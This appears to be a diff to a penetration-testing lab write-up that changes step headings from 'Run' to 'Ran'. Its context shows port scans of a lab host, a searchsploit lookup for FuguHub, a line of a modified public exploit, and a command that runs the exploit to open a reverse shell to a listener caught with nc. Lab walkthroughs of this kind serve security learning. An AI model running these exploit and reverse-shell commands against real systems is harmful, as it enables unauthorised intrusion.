@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
 sudo autorecon 192.168.112.25
@@ -48,7 +48,7 @@ Open ports discovered:
     - `https://192.168.112.25:9999/blog/`
   - The pages on port 9999 appear to be the same as those hosted on port 8082.
 
-Run a more targeted `nmap` scan with service and OS detection:
+Ran a more targeted `nmap` scan with service and OS detection:
 
 ```
 PORT     STATE SERVICE  VERSION
@@ -82,7 +82,7 @@ PORT     STATE SERVICE  VERSION
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
-Run a full port scan to confirm all open ports:
+Ran a full port scan to confirm all open ports:
 
 ```
 nmap -sS -p- -Pn 192.168.112.25
@@ -107,7 +107,7 @@ Port 80 returns a 403 Forbidden response. Explore `http://192.168.112.25/readme.
  Note that FuguHub's Let's Encrypt options must be set in bd(d).conf
 ```
 
-Search for known exploits against FuguHub:
+Searched for known exploits against FuguHub:
 
 ```
 searchsploit fuguhub
@@ -153,7 +153,7 @@ diff 51550.py 51550-modified.py
 >         r = s.get(f"https://{url}:9999/images/rev.lsp", verify=False)
 ```
 
-Run the modified exploit and catch the reverse shell with `nc`:
+Ran the modified exploit and caught the reverse shell with `nc`:
 
 ```
 python3 51550-modified.py -r 192.168.112.25 -rp 8082 -l 192.168.45.189 -p 4443
